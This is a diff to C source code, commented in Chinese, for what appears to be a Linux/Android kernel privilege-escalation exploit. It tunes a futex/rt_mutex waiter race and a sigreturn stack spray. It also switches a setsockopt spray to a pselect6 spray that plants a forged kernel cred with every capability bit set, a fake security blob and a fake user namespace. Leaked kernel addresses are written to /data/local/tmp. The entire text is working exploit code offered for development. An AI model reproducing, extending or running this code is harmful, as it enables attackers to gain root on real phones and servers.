@@ -2250,6 +2250,29 @@ static void *w_thr(void *a)
           if(e&&e[0]) g_sig_payload[10]=g_stack_base+(unsigned long)strtoull(e,NULL,0);
           e=getenv("G12_SIG_LOCK"); if(e&&e[0]) g_sig_payload[10]=strtoull(e,NULL,0);
           e=getenv("G12_SIG_PRIO"); if(e&&e[0]) g_sig_payload[11]=strtoull(e,NULL,0);
+          if (getenv("G12_SIG_CLEAN1")) {   /* A252: sigreturn 喷涂装 CLEAN1（无字段校验）
+                                             * waiter = g_stack_base+0x3ce0; word w -> payload[w+3] */
+              unsigned long _wa = g_stack_base + 0x3ce0UL;
+              unsigned long _lk = _wa + 0x50UL;
+              unsigned long _X  = _wa + 0xa0UL;
+              if (!getenv("G12_SIG_PC"))    g_sig_payload[3] = g_pc;      /* \u9ed8\u8ba4\u7528 run_stage \u7684 pc\uff08\u5df2\u5e26 slide\uff09 */
+              if (!getenv("G12_SIG_RIGHT")) g_sig_payload[4] = g_right;   /* \u9ed8\u8ba4\u7528 run_stage \u7684 right */
+              g_sig_payload[5] = 0;
+              g_sig_payload[6] = g_sig_payload[7] = g_sig_payload[8] = 0;
+              g_sig_payload[9] = 0;
+              g_sig_payload[10] = _lk;
+              g_sig_payload[11] = 110;
+              g_sig_payload[12] = 0;
+              g_sig_payload[13] = 0; g_sig_payload[14] = 0;
+              g_sig_payload[15] = _X;
+              g_sig_payload[16] = _X;
+              g_sig_payload[17] = g_cur;
+              g_sig_payload[23] = 0; g_sig_payload[24] = 0; g_sig_payload[25] = 0;
+              g_sig_payload[30] = _lk;
+              g_sig_payload[31] = 50;
+              { char _b[96]; snprintf(_b, sizeof _b, "clean1-spray wa=%#lx lk=%#lx X=%#lx cur=%#lx",
+                                      _wa, _lk, _X, (unsigned long)g_cur); mark(_b); }
+          }
           /* \u2605A194: 直接写 waiter word 10..15（假 rt_mutex 放 waiter+0x50，owner=0） */
           { static const char *const _wn[6] = {"G12_SIG_W10","G12_SIG_W11","G12_SIG_W12",
                                                "G12_SIG_W13","G12_SIG_W14","G12_SIG_W15"};
@@ -2283,6 +2306,10 @@ static void *w_thr(void *a)
     /* no syscall between the requeue and the deliberate stack write */
     waitv(&g_stamp_go);
     stamp_waiter();
+    { char _b[96]; snprintf(_b, sizeof _b, "stamp-ret=%d rr=%d errno=%d sb=%#llx cred=%#llx",
+                            g_stamp_ret, g_stamp_rr, g_stamp_errno,
+                            (unsigned long long)g_stack_base,
+                            (unsigned long long)g_cred_addr); mark(_b); }   /* A249 */
     g_w_stamped = 1;
     __sync_synchronize();
     /* ★2603: G12_FAST_TRIG=1 —— stamp 完成后立刻触发 H_B，
@@ -2459,19 +2486,41 @@ static int do_credstamp(void)
         *(uint32_t *)(ns + 0x48) = 0;
         *(uint32_t *)(ns + 0x4c) = 1;
     }
-    s = socket(AF_INET, SOCK_DGRAM, 0);
-    errno = 0;
-    r = setsockopt(s, IPPROTO_IP, 46 /* MCAST_JOIN_SOURCE_GROUP */, buf, 264);
-    printf("[credstamp] base=%#llx cred_addr=%#llx blob=%#llx ret=%d errno=%d\n",
-           (unsigned long long)g_stack_base,
-           (unsigned long long)(g_stack_base + 0x3c60 + 0x00),
-           (unsigned long long)(g_stack_base + 0x3c60 + 0x80), r, errno);
-    fflush(stdout);
+    /* ---- A250: 改用 pselect（无字段校验，240B 全可控）----
+     * 落点：core_sys_select 的 stack_fds ≈ base + G12_PS_BUF（默认 0x3cc8，QEMU 实测值）
+     * cred@+0x00(128B) / blob@+0x80 / user_ns@+0x90(uid_map@gid_map)；buf+0x8c 留非零给"源地址" */
+    {
+        struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+        long nfds = 640;                    /* 3*80 = 240B ≤ 256B ⇒ 留在栈上 */
+        size_t sz = (size_t)(((nfds + 63) / 64) * 8);
+        unsigned char *fs = (unsigned char *)calloc(1, sz * 3);
+        struct rlimit rl; rl.rlim_cur = (rlim_t)(nfds + 4096); rl.rlim_max = rl.rlim_cur;
+        setrlimit(RLIMIT_NOFILE, &rl);
+        if (!fs) { printf("[credstamp] calloc failed\n"); return 1; }
+        *(uint32_t *)(fs + 0x00) = 0x400;                    /* cred.usage */
+        *(uint64_t *)(fs + 0x30) = 0x3ffffffffffULL;         /* cap_permitted */
+        *(uint64_t *)(fs + 0x38) = 0x3ffffffffffULL;         /* cap_effective */
+        *(uint64_t *)(fs + 0x40) = 0x3ffffffffffULL;         /* cap_bset */
+        *(uint64_t *)(fs + 0x68) = g_stack_base + 0x3cc8 + 0x90;   /* cred.user_ns -> fake */
+        *(uint64_t *)(fs + 0x78) = g_stack_base + 0x3cc8 + 0x80;   /* cred.security -> blob */
+        *(uint32_t *)(fs + 0x80) = 1; *(uint32_t *)(fs + 0x84) = 1;/* blob osid/sid = 1 */
+        *(uint32_t *)(fs + 0x8c) = 0x7f000001UL;             /* 占位（无害） */
+        /* fake user_namespace @0x90 : identity uid_map/gid_map */
+        *(uint32_t *)(fs + 0x90) = 1; *(uint32_t *)(fs + 0x94) = 0;
+        *(uint32_t *)(fs + 0x98) = 0; *(uint32_t *)(fs + 0x9c) = 1;
+        *(uint32_t *)(fs + 0xd0) = 1; *(uint32_t *)(fs + 0xd4) = 0;
+        *(uint32_t *)(fs + 0xd8) = 0; *(uint32_t *)(fs + 0xdc) = 1;
+        { long k; for (k = 0; k < nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
+        errno = 0;
+        r = (int)syscall(SYS_pselect6, (int)nfds, fs, fs + sz, fs + 2*sz, &tv0, (void *)0);
+        printf("[credstamp] pselect ret=%d errno=%d\n", r, errno);
+        free(fs);
+    }
     {   /* 把地址落盘，供 main 进程读取 */
         int f = open("/data/local/tmp/gl_cred_addr", O_WRONLY|O_CREAT|O_TRUNC, 0644);
         if (f >= 0) { char b[64]; int n = snprintf(b, sizeof b, "%llx %llx\n",
-                          (unsigned long long)(g_stack_base + 0x3c60 + 0x00),
-                          (unsigned long long)(g_stack_base + 0x3c60 + 0x80));
+                          (unsigned long long)(g_stack_base + 0x3cc8 + 0x00),
+                          (unsigned long long)(g_stack_base + 0x3cc8 + 0x80));
                       if (write(f, b, n) > 0) fsync(f); close(f); }
     }
     for (;;) __asm__ __volatile__("yield" ::: "memory");   /* 纯用户态自旋 */
